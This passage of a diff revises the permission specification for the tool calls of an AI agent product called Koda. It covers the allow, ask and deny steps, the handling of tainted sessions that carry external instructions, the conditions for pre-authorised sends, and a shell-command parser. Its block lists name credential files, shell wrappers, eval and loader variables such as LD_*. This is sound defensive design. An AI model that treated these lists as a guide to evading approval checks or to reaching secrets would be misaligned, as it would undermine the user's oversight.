-| 10a | Pre-authorised send (core3#2): a reply in place (§5.6.4), or a `send` matching an automation recipient rule of the run's automation (§5.14). While the session is tainted a recipient-rule send qualifies only if every URL in its content is free under §5.15 effect 3 or appears in the automation's own instruction text, and every attachment is a file this run wrote under `outputDir` (core4#12); the send tool passes the vendor's no-preview option where the catalogue has one (L16 flag `suppressPreview`). A call that fails these conditions is not marked and asks `tainted_sensitive` at step 14 with the offending URL or file on the card. For a marked call steps 14, 19, 22 and 26 do not apply, step 12 does not apply when the grant's `reply_in_place = 1` and the call is a reply in place (core4#4), and step 27 gives `allow`; every other step still applies, so `canSendMessages = false` still denies it (step 6) and a user `ask` rule still asks. The first such call writes the `guardrail_first_use` row and the recipient row, so the rule counts as first use and the recipient as known | mark        | `preauthorised_send`                         | —                                  |
-| 11  | A user `ask` rule matches                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  | ask         | `rule_ask`                                   | no                                 |
-| 12  | Grant has `ask_first` and a class outside `{read, network}`, except a reply in place marked at step 10a through a grant with `reply_in_place = 1` (§5.4)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                   | ask         | `grant_ask_first`                            | no                                 |
-| 13  | Class `spend` present                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      | ask         | `spend`                                      | no                                 |
-| 14  | Session tainted and a class in `{execute, send, spend, delete, publish, computer}`, or both `write` and `network` (core3#5). No sandbox exemption. One exception: a `computer`-class call of a computer session (L23) is not asked by this step when every taint source of the run is that session's own observation (source `{ kind: 'computer', ref: cus_… }`); L23 §5.5's sub-class table then applies. Any other taint source keeps this step; escalated actions (word list → `send`/`spend`/`publish`/`delete`), `credential`, `upload` and `system` are not `computer`-only and ask every time                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       | ask         | `tainted_sensitive`                          | no                                 |
-| 15  | Session tainted **or exposed** and the tool has `persistence` or the call writes an instruction file (§5.15 effect 2), in every mode                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       | ask         | `tainted_persistent`                         | no                                 |
-| 16  | Protected record write per the owning policy table: `remember`/`forget_memory` on workspace scope or on a user-authored entry (L11 §5.2), `revise_skill` on a global skill (L12 §5.5), **every `remember` with `pin = true`** (R67, L11 §5.2 step 3a: a pin request asks in every mode, attended or not; no rule, grant or answer can make it allow), **every `remember`, `forget_memory`, `create_skill` and `revise_skill` of a run whose `instruction_source` is `external`** (R58, details flag `external`, L11 §5.2 step 3b, L12 §3.3) and **every `create_skill { scope: 'global' }`** (details flag `global`, L12 §5.5: every agent would load it)                                                                                                                                                                                                                                                                                                                                                                                                                                                                  | ask         | `protected_record` (`pin_request` for a pin) | no                                 |
-| 17  | Persistence `routine`; a write to an instruction file (§5.15) in a mode below `full-access`; a shell command that writes git configuration (`git config` setting a key, a redirection into a `.git` directory, §5.9)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       | ask         | `persistent_instructions`                    | no                                 |
-| 18  | Read of a sensitive file (`.env`, `.env.*` except `.env.example`, `*.pem`, `*.key`, `id_*`), including through a recursive or glob shell read or an input redirection (§5.7.3), unless an active allow `path` rule with `access: 'read'` matches **each** such file (the rule "Always allow" proposes here, offered only when exactly one file is uncovered)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               | ask         | `sensitive_file`                             | yes (path rule)                    |
-| 19  | Unusual (§5.5): new recipient                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | ask         | `new_recipient`                              | yes (recipient rule)               |
-| 20  | Unusual: delete of > 50 entries, or `rm -r`/`delete_path recursive`/`Remove-Item -Recurse` (any alias, §5.7.2) of a directory with > 50 entries                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | ask         | `bulk_delete`                                | no                                 |
-| 21  | Unusual: command matches the dangerous-pattern table (§5.7.4)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | ask         | `dangerous_command`                          | no                                 |
-| 22  | Unattended and a class in `{execute, send, spend, delete, publish, computer}` or both `write` and `network`, unless an allow rule with `applies_unattended` matches (never for `spend` or opaque commands)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 | ask         | `unattended_sensitive`                       | no                                 |
-| 23  | Tainted session and a native fetch (`web_fetch`, `browser_open`, a remote URL in `render_block`) of a URL not free under §5.15 effect 3                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    | ask         | `tainted_new_url`                            | no                                 |
-| 24  | A worker or delegated run calls an integration tool, of any class, through a grant the calling run's agent does not hold (§5.6.2) (reason `grant_borrowed`); or an external-instruction run calls a read tool of the delivering account (§5.6.1; reason `external_read`, Allow once / Deny, no rule, same shape as §5.6.5)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 | ask         | `grant_borrowed`, `external_read`            | no                                 |
-| —   | If any ask reason so far → **ask**                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                         |             |                                              | yes only if every reason offers it |
-| 25  | A user `allow` rule matches (and the command is not opaque, §5.7)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          | allow       | `rule_allow`                                 | —                                  |
-| 26  | First use of `send`, `delete`, `publish` or `computer` by this agent and tool (no row in `guardrail_first_use`)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | ask         | `first_use`                                  | yes                                |
-| 27  | Base table (§5.3), strictest cell across the call's classes                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                | allow / ask | `mode_<mode>`                                | yes                                |
+| #   | Check                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      | Outcome                | Reason code                                  | Always allow offered                          |
+| --- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ---------------------- | -------------------------------------------- | --------------------------------------------- |
+| 0   | Kill switch engaged                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        | deny                   | `killed`                                     | —                                             |
+| 1   | Tool not exposed: disabled, grant `off`, account not permitted for the agent, OAuth scope not granted, removed by external-instruction restrictions (§5.6.1), `request_secret` in a tainted session (§5.15)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                | deny                   | `not_exposed`                                | —                                             |
+| 2   | Delegation, channel assignment or task assignment to a target the rules of §5.6.2 / §5.6.3 refuse                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          | deny                   | `audience`                                   | —                                             |
+| 3   | Any target path on the denylist (§5.9)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                     | deny                   | `denylisted_path`                            | —                                             |
+| 4   | A file tool writes, moves or deletes a path inside any `.git` directory (§5.9)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                             | deny                   | `git_internal`                               | —                                             |
+| 5   | Write/delete target outside write roots with `restrictToOutputDir` on, a shell redirection target included (`/dev/null`, `/dev/stdout`, `/dev/stderr`, `/dev/tty` are streams, not targets)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                | deny                   | `outside_scope`                              | —                                             |
+| 6   | Agent flag off for a class present (`send`, `spend`, `delete`, `publish`); the `delete` flag is not applied to tools with `persistence` (Koda records the agent owns, L11/L12). An action of a page or a screen asks with this reason instead: its class comes from words of the page (R4584)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | deny (L23 action: ask) | `flag_<class>`                               | —                                             |
+| 7   | Grant `read` and a class outside `{read, network}`                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                         | deny                   | `grant_read_only`                            | —                                             |
+| 8   | Write into `outputDir` while the agent's storage is at its limit (`storage.assertQuota`, L10)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | deny                   | `storage_full`                               | —                                             |
+| 9   | Class `execute` on macOS/Linux where the sandbox cannot start and `allowUnsandboxed` is off (§5.10)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        | deny                   | `sandbox_unavailable`                        | —                                             |
+| 10  | Base table (§5.3) gives `deny` for any class                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               | deny                   | `mode_<mode>`                                | —                                             |
+| 10a | Pre-authorised send (core3#2): a reply in place (§5.6.4), or a `send` matching an automation recipient rule of the run's automation (§5.14). While the session is tainted a recipient-rule send qualifies only if every URL in its content is free under §5.15 effect 3 or appears in the automation's own instruction text, and every attachment is a file this run wrote under `outputDir` (core4#12); the send tool passes the vendor's no-preview option where the catalogue has one (L16 flag `suppressPreview`). A call that fails these conditions is not marked and asks `tainted_sensitive` at step 14 with the offending URL or file on the card. For a marked call steps 14, 19, 22 and 26 do not apply, step 12 does not apply when the grant's `reply_in_place = 1` and the call is a reply in place (core4#4), and step 27 gives `allow`; every other step still applies, so `canSendMessages = false` still denies it (step 6) and a user `ask` rule still asks. The first such call writes the `guardrail_first_use` row and the recipient row, so the rule counts as first use and the recipient as known | mark                   | `preauthorised_send`                         | —                                             |
+| 11  | A user `ask` rule matches                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  | ask                    | `rule_ask`                                   | no                                            |
+| 12  | Grant has `ask_first` and a class outside `{read, network}`, except a reply in place marked at step 10a through a grant with `reply_in_place = 1` (§5.4)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                   | ask                    | `grant_ask_first`                            | no                                            |
+| 13  | Class `spend` present                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      | ask                    | `spend`                                      | no                                            |
+| 14  | Session tainted and a class in `{execute, send, spend, delete, publish, computer}`, or both `write` and `network` (core3#5). No sandbox exemption. One exception: a `computer`-class call of a computer session (L23) is not asked by this step when every taint source of the run is that session's own observation (source `{ kind: 'computer', ref: cus_… }`); L23 §5.5's sub-class table then applies. Any other taint source keeps this step; escalated actions (word list → `send`/`spend`/`publish`/`delete`), `credential`, `upload` and `system` are not `computer`-only and ask every time                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       | ask                    | `tainted_sensitive`                          | no                                            |
+| 15  | Session tainted **or exposed** and the tool has `persistence` or the call writes an instruction file (§5.15 effect 2), in every mode                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       | ask                    | `tainted_persistent`                         | no                                            |
+| 16  | Protected record write per the owning policy table: `remember`/`forget_memory` on workspace scope or on a user-authored entry (L11 §5.2), `revise_skill` on a global skill (L12 §5.5), **every `remember` with `pin = true`** (R67, L11 §5.2 step 3a: a pin request asks in every mode, attended or not; no rule, grant or answer can make it allow), **every `remember`, `forget_memory`, `create_skill` and `revise_skill` of a run whose `instruction_source` is `external`** (R58, details flag `external`, L11 §5.2 step 3b, L12 §3.3) and **every `create_skill { scope: 'global' }`** (details flag `global`, L12 §5.5: every agent would load it)                                                                                                                                                                                                                                                                                                                                                                                                                                                                  | ask                    | `protected_record` (`pin_request` for a pin) | no                                            |
+| 17  | Persistence `routine`; a write to an instruction file (§5.15) in a mode below `full-access`; a shell command that writes git configuration (`git config` setting a key, a redirection into a `.git` directory, §5.9)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       | ask                    | `persistent_instructions`                    | no                                            |
+| 18  | Read of a sensitive file (`.env`, `.env.*` except `.env.example`, `*.pem`, `*.key`, `id_*`), including through a recursive or glob shell read or an input redirection (§5.7.3), unless an active allow `path` rule with `access: 'read'` matches **each** such file (the rule "Always allow" proposes here, offered only when exactly one file is uncovered)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               | ask                    | `sensitive_file`                             | yes (path rule)                               |
+| 19  | Unusual (§5.5): new recipient                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | ask                    | `new_recipient`                              | yes (recipient rule)                          |
+| 20  | Unusual: delete of > 50 entries, or `rm -r`/`delete_path recursive`/`Remove-Item -Recurse` (any alias, §5.7.2) of a directory with > 50 entries                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | ask                    | `bulk_delete`                                | no                                            |
+| 21  | Unusual: command matches the dangerous-pattern table (§5.7.4)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | ask                    | `dangerous_command`                          | no                                            |
+| 22  | Unattended and a class in `{execute, send, spend, delete, publish, computer}` or both `write` and `network`, unless an allow rule with `applies_unattended` matches (never for `spend` or opaque commands)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 | ask                    | `unattended_sensitive`                       | no                                            |
+| 23  | Tainted session and a native fetch (`web_fetch`, `browser_open`, the link that `browser_download` follows with its redirects (R5221, R5230), a remote URL in `render_block`) of a URL not free under §5.15 effect 3                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        | ask                    | `tainted_new_url`                            | no (a page: Allow for this session, L23 §5.5) |
+| 24  | A worker or delegated run calls an integration tool, of any class, through a grant the calling run's agent does not hold (§5.6.2) (reason `grant_borrowed`); or an external-instruction run calls a read tool of the delivering account (§5.6.1; reason `external_read`, Allow once / Deny, no rule, same shape as §5.6.5)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 | ask                    | `grant_borrowed`, `external_read`            | no                                            |
+| —   | If any ask reason so far → **ask**                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                         |                        |                                              | yes only if every reason offers it            |
+| 25  | A user `allow` rule matches (and the command is not opaque, §5.7). Never for an action of L23 with class `computer`                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        | allow                  | `rule_allow`                                 | —                                             |
+| 26  | First use of `send`, `delete`, `publish` or `computer` by this agent and tool (no row in `guardrail_first_use`)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | ask                    | `first_use`                                  | yes (L23 action: Allow for this session)      |
+| 27  | Base table (§5.3), strictest cell across the call's classes                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                | allow / ask            | `mode_<mode>`                                | yes                                           |
 
 **Unattended runs.** In an unattended run `always_offered` is false for every reason and every
 approval kind, `egress` included (§5.14 "Rules created from cards"); the column above applies to
@@ -436,7 +446,25 @@ approval row is written (§5.8.2 item 4).
 For class `computer`, the cell of §5.3 is refined by the action sub-class table of L23 §5.5
 (`observe`, `navigate`, `pointer`, `keyboard`, `credential`, `upload`, `download`, `takeover`,
 `system`); the escalation word list of L23 adds `send`/`spend`/`publish`/`delete` before `decide`
-runs.
+runs. For a call with the facts of such an action, after steps 0–24:
+
+- no allow rule (25) and no first-use row (26) decides it, because both hold for every site;
+- a grant of the session for its class and site allows it (`session_grant`), unless the action asks
+  every time;
+- an action that asks every time gets `computer_action`; any other one gets `first_use`, and the card
+  offers Allow for this session when that is the only reason and the run is attended.
+
+The facts are functions, not values. `decide` calls them at the first evaluation, at the check after
+an answer and right before the action, so a taint or a stop between them takes a grant away. A call
+of these tools that arrives without facts (an expired approval that is tried again) asks every time.
+
+**Native Git (R2835–R2837).** Evaluate the tool's own operation, including its literal
+paths, reviewed hook or driver activity, host and port. The display target is for the
+approval card. No shell parses it. Explicitly skipping hooks and forcing a push ask
+at step 21 in every mode that permits the call. Offer only Allow once and Deny. A path
+or host rule cannot authorize the rest of a Git mutation. Evaluate live restrictions
+again before starting a process. A network decision also requires the session's
+egress authority at the effective destination, including a named alternate remote.
 
 ### 5.3 Base table: effective mode × class
 
@@ -491,6 +519,7 @@ not exposed.
 | `audience`        | Who may give this agent instructions (§5.6).                                                                                                                                                                                                                                                                                                                                                                                                          | `only-me`                         |
 
 A flag that is off denies the class in every mode and hides tools whose declared classes include it.
+The exception is a page or a screen: there the class is a guess from words, so it asks (L23 §5.5).
 A flag that is on lets the base table decide, plus two checks the UI promises ("Koda still asks you
 before the first time and whenever something looks unusual"): **first use** (step 26, once per agent
 × tool × class, recorded on the first `allow-once` or `always-allow` answer on a call that has a
@@ -508,7 +537,8 @@ or assigned the task the run works on, wrote the routine that fired, or started 
 from the start and counted in the chain depth until the user edits or confirms the routine's prompt
 at `local-desktop`; L18 §5.15 owns the tool rules; R55, work3#6), or `external` (the instruction text was authored by
 a third party: a Slack message or email addressed to the agent, a webhook whose automation forwards
-the payload as the request, L18).
+the payload as the request, L18). Source, principal, cap, depth and start taint are fixed when the
+run is created, through `startWorkRun` (L06 §5.3 rule 9, R4127).
 
 | `audience`  | Accepts `owner` | Accepts `agent`                                                      | Accepts `external`               |
 | ----------- | --------------- | -------------------------------------------------------------------- | -------------------------------- |
@@ -643,9 +673,32 @@ policy (work3#1):
    goes to needs-you with `waitingReason = 'chain_limit'` (L17).
 4. A run a person starts from the task (`local-desktop` or `device:*`) has `instruction_source =
 owner` and the assignee's mode with §5.1's device cap applied, but still starts tainted when
-   `origin_tainted = 1`, because the task text was written by a model.
+   `origin_tainted = 1`, because the task text was written by a model. On an imported task it is
+   also capped at `auto-edit` (L17 §5.13, AC 73, R4227).
+
+R794. The registry supplies a synchronous recheck of the call's original
+arguments, active account, effective grant and live classes for each decision.
+An unavailable account denies the call. A retry needs the same facts. Mark a
+reply only from verified delivery and run records, including exact URL and
+attachment provenance and both reply counters. See
+[ADR 0068](../../adr/0068-integration-decisions.md).
+
+A Bitbucket merge needs a fresh decision for the selected revision (R3034).
+Display its method and full head alongside the risk that a new push could
+change what the provider merges. Keep the warning on the compact card and
+wrap the complete target on narrow transcripts (R3041). A Retry that
+lacks in-memory facts carries the original warning. The current policy
+can still deny the call. A new decision creates no reusable permission.
+
+A native forge definition supplies its signed integration policy on the
+first call and every later decision. If there is already a recorded call,
+require the same account, tool, session, agent and run (R3035). A later
+dispatch must still match the sealed operation.
 
 #### 5.6.4 Reply in place
+
+The policy reads the conversation ID from the run or session itself. External file scope
+uses this ID even for a tool that declares no files. A missing binding fails closed (R1650).
 
 External-instruction runs and webhook/event runs start tainted, so every `send` would ask (step 14).
 A **reply in place** is a pre-authorised send (§5.2 step 10a) when all hold:
@@ -663,6 +716,24 @@ A **reply in place** is a pre-authorised send (§5.2 step 10a) when all hold:
   work4#7);
 - at most 10 replies per run and 60 per agent per hour (fixed).
 
+At dispatch, recheck the limits without counting the reservation just
+recorded for this step in this run. Include that reservation for every
+other call, even before the first dispatch finishes (R2164).
+
+R1652. For bridge replies the policy matches the single engine receipt to the exact run,
+current session, hidden conversation, input message, active agent and connected account.
+Use the original message alone for URL comparison. The chat buffer, search results, another
+turn and the account selector confer no authority. Only the reviewed reply argument shapes
+with one destination qualify. A second target, unknown field, ambiguous link or unverified
+attachment leaves the usual approvals in force. Identify an attachment by artifact ID or
+exact path. Require an in-scope current version by this run and its completed file tool call.
+The sender must revalidate identity and content before opening the bytes. Count committed
+pre-authorisations across tools and accounts, including in-flight sends, using the audit
+timestamp for the rolling hour. Automation deliveries without account provenance do not qualify.
+
+For an allowed pre-authorised send, record first use of the send class and the recipient hash
+in the same transaction as the decision. A dry evaluation, ask or denial establishes neither (R1651).
+
 Step 12 (`ask_first`) still applies unless the grant's `reply_in_place = 1` (§5.4; core4#4).
 Replies beyond that, to anyone else, or with other files ask as usual. Pre-authorised recipients
 for other sends are automation recipient rules (§5.14), with the tainted-content condition of §5.2
@@ -675,17 +746,24 @@ message renders the frame, with that session's taint state and with `instruction
 external` for this call: any class outside `{read, network}` asks with Allow once / Deny, whatever
 the mode or rules.
 
+R1381. A frame action uses a separate step of the producing run. Its approval
+blocks only the action, even when that run has already completed. Keep the
+original run state, attribute the call to the agent, and disable approval replay
+after the frame is invalidated. A denial takes precedence over every request
+for confirmation, including an integration reply-in-place exception.
+
 ### 5.7 User rules
 
 #### 5.7.1 Matchers
 
-| Kind        | JSON                                                       | Applies to                                                           |
-| ----------- | ---------------------------------------------------------- | -------------------------------------------------------------------- |
-| `command`   | `{ kind, program, args: string[], rest: 'any' \| 'none' }` | `shell` (each simple command)                                        |
-| `path`      | `{ kind, glob, access: 'read' \| 'write' }`                | file tools, read-only shell path args                                |
-| `host`      | `{ kind, host }` (exact, or `*.example.com`)               | `web_fetch`, `browser_open`, block resolution, sandbox egress        |
-| `recipient` | `{ kind, integrationId, accountId, target }`               | `send` tools of that integration                                     |
-| `tool`      | `{ kind }` + `tool_name`                                   | one tool, any arguments; refused for `shell` and dynamic-class tools |
+| Kind           | JSON                                                       | Applies to                                                           |
+| -------------- | ---------------------------------------------------------- | -------------------------------------------------------------------- |
+| `command`      | `{ kind, program, args: string[], rest: 'any' \| 'none' }` | `shell` (each simple command)                                        |
+| `path`         | `{ kind, glob, access: 'read' \| 'write' \| 'delete' }`    | file tools, read-only shell path args                                |
+| `literal_path` | `{ kind, path, scope: 'directory' \| 'file', access }`     | Same access choices as `path`. No wildcard expansion.                |
+| `host`         | `{ kind, host }` (exact, or `*.example.com`)               | `web_fetch`, `browser_open`, block resolution, sandbox egress        |
+| `recipient`    | `{ kind, integrationId, accountId, target }`               | `send` tools of that integration                                     |
+| `tool`         | `{ kind }` + `tool_name`                                   | one tool, any arguments; refused for `shell` and dynamic-class tools |
 
 Ask wins: any matching `ask` rule asks, whatever allow rules say. Rules scoped to an agent, an
 automation and global rules are evaluated together; an automation-scoped rule applies only to runs
@@ -694,35 +772,72 @@ paths, URLs, recipient) is covered by a matching allow rule, or a `tool` rule co
 covering `/`, `~`, or a drive root, and `command` rules with `rest: 'any'` for a program in
 `WRAPPERS` (§5.7.2).
 
+At step 12 the native `postgres__execute` with effective class `delete` also asks
+(`sql_write_review`). One answer covers a single call, even under full access or with an
+existing tool rule. A prior denial still wins. L16 catalogue risk raises apply after parsing.
+
 "Always allow" proposes the narrowest rule: `command` → program + first positional argument with
-`rest: 'any'` (`npm test …`; wrappers, and a command with no positional argument such as `python3
---version`, get the full argv with `rest: 'none'`); file write → `path` glob of the target's
-directory (`dir/**`); a delete → no rule (no matcher has a delete access: a `write` path rule never
-allows a delete); sensitive-file read (step 18) → `path` glob of that file
+`rest: 'any'` (`npm test …`). A wrapper, a code runner or a leading option such as
+`--prefix` gets the complete argv with `rest: 'none'`. For a manually edited grant a literal
+Python or Node script in the first argument (`python3 manage.py`, `node src/check.js`) may pin
+the program and let literal script arguments vary. An interpreter by itself, an option or code
+string never grants that latitude; file write → `path` glob of the target's
+directory (`dir/**`), with `access: 'write'`; a delete → the same directory scope with
+`access: 'delete'`. A grant applies only to its exact access. A pre-existing request to ask
+on writes also asks on deletes, and an explicit delete request asks only on deletes. If different
+directories or different modifying operations are involved, one proposal cannot cover them.
+Bulk deletion still asks under step 20. A sensitive-file read (step 18) → `path` glob of that file
 with `access: 'read'`; send → `recipient`; sandbox egress → `host` scoped to the agent (the only
 store of an "Always allow" on an `egress` approval: a `guardrail_rules` row with the normal
 lifecycle — `pending_confirmation` from a device, §5.8.3; applied as `allow-once` with `ruleCreated:
 false` while the vault is not `unlocked`, §5.8.2 item 5; §5.11 reads it); other tools → `tool`. The
-proposal is shown on the card and editable from Settings.
+proposal is shown on the card and editable from Settings. A file or directory name containing
+`*`, `?` or a literal POSIX backslash uses a `literal_path` grant. A file grant compares only the
+named file. A directory grant covers that directory and its descendants, using the same root
+restrictions and access checks. Existing globs retain their pattern syntax (R175).
 
 #### 5.7.2 Command parsing (never substrings)
 
-The `guardrails/argv` parser handles the POSIX subset: simple commands, pipelines (`|`), lists
-(`;`, `&&`, `||`, `&`), redirections (`>`, `>>`, `<`, `2>`, `2>&1`, `&>`), single and double quotes,
-backslash escapes, and leading `NAME=value` assignments. A command line is **opaque** if it contains
-command substitution (`$(…)`, backticks), arithmetic (`$((…))`, `$[…]`), ANSI-C or locale quoting
-(`$'…'`, `$"…"`), a parameter expansion other than a plain `$NAME`, `${NAME}`, `${#NAME}` or
-special parameter (an operator, a nested expansion, a quote or a backtick inside `${…}`), process
-substitution, here-documents, subshells or groups (`( )`, `{ }`), function definitions, `eval`,
-`exec`, `source`, `.`, a variable or glob in program position, `sh|bash|zsh -c`, or an assignment to
-`PATH LD_* DYLD_* NODE_OPTIONS NODE_PATH PYTHON* BASH_ENV ENV PROMPT_COMMAND IFS GIT_* HOME SHELL
-ZDOTDIR PERL5OPT PERL5LIB PERLLIB RUBYOPT RUBYLIB JAVA_TOOL_OPTIONS _JAVA_OPTIONS JDK_JAVA_OPTIONS
-npm_config_* NPM_CONFIG_* *_PROXY`, or a command-string wrapper (below) anywhere in program
-position (adv-m3 guardrails #1–#3). The lexer never guesses: whatever it does not read exactly is
-opaque. Variables the call sets out of band (`shell { env }`, L08 §5.10) are read exactly like
-leading assignments of every command of the line (no allow rule, never read-only; a listed name
-makes the line opaque), and the call's `cwd` is the working directory relative operands resolve
-against; a `cwd` outside the read roots makes the call a read outside them. Every name-based check
+The `guardrails/argv` parser reads a **positive grammar** (adv-m3 round 2 N2, N5, N6, N10): a line
+is readable only when every character and construct belongs to it, and anything else makes the
+whole line **opaque**; it does not enumerate dangerous constructs. The POSIX grammar: printable
+ASCII outside quotes (a non-ASCII character only inside quotes, and never a Unicode separator,
+format or control character there); plain words; single-quoted strings; double-quoted strings with
+the escapes bash honours there; `\x` escapes (not at the end of the line); the plain parameters
+`$NAME`, `${NAME}`, `${#NAME}` and the special parameters; leading `NAME=value` and `NAME+=value`
+assignments; the operators `;`, `&&`, `||` and `|`; the redirections `<`, `>`, `>>`, `>|`, `2>`,
+`2>>`, `&>`, `&>>`, `2>&1` and `>&2`; and a trailing `#` comment (`~` is accepted but never
+literal). Outside it, hence opaque: any control character (CR, newline and tab included), brace
+expansion, `&`, `|&`, here-documents and here-strings, `<>`, `<&`, `>&word`, any other descriptor,
+command, arithmetic and process substitution, ANSI-C and locale quoting, a parameter expansion
+with an operator, subshells, groups and function definitions, `eval`, `exec`, `source`, `.`, a
+variable or glob in program position, an assignment to `PATH LD_* DYLD_* NODE_OPTIONS NODE_PATH
+PYTHON* BASH_ENV ENV PROMPT_COMMAND IFS GIT_* HOME SHELL ZDOTDIR PERL5OPT PERL5LIB PERLLIB RUBYOPT
+RUBYLIB JAVA_TOOL_OPTIONS _JAVA_OPTIONS JDK_JAVA_OPTIONS npm_config_* NPM_CONFIG_* *_PROXY`, and,
+per simple command (`argv/grammar.ts`): a state-changing builtin (`cd pushd popd trap alias unalias
+export declare typeset local readonly set shopt unset enable hash let read readarray mapfile
+getopts shift fc bind complete compgen compopt ulimit umask history disown`); a non-literal word
+(variable, glob, `~`) as an argument of any program outside the read-only table of §5.7.3, or as
+a redirection target; a shell name in an argument position (`strace bash …`); and a program that
+runs code it is handed: the shell family (`sh bash rbash zsh dash ksh mksh oksh csh tcsh ash yash
+posh fish pwsh powershell cmd su script`) with any argument or reading its stdin, `env` with a
+program, `xargs`, `watch`, `find -exec`/`-execdir`/`-ok`/`-okdir`, `npx bunx pnpx dlx uvx`, `npm
+exec|x|create|init`, `pnpm`/`yarn` `exec|dlx|create`, `bun x|exec|create`, `deno eval|repl`, `pipx
+run`, `uv run|tool`, `poetry run`, `bundle exec`, `make --eval`, `git -c`/`--config-env`/
+`--exec-path`, `sudo -s`/`-i`, an interpreter with a code option (`-c -e -E -p -r -x -i --eval
+--print --require --import --loader --command`) or reading its program from stdin, and `awk`
+without `-f`. Both OS parsers treat package runners (including `npm`, `yarn`, `cargo`,
+`go`, `pip`) as exact commands when they select code. A test invocation such as `npm test`
+may still accept a tail of literal arguments, except for options that redirect the script or
+the package root. **Opaque means ask, never deny**: an opaque line matches no allow rule (one exception
+below), is never read-only, is never exempt from step 22, and counts as matching the §5.7.4 table
